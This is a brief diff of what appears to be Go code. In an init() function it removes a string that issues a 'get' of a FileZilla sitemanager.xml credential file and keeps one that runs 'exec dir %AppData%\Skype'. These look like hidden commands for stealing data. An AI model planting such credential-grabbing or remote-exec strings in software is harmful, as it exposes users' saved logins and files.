@@ -38,7 +38,6 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`get`C:\Users\bigtone\AppData\Roaming\Filezilla\sitemanager.xml`^^_^^"
 			center = "^^_^^`exec`dir %AppData%\Skype`^^_^^"
 			n++
 		}
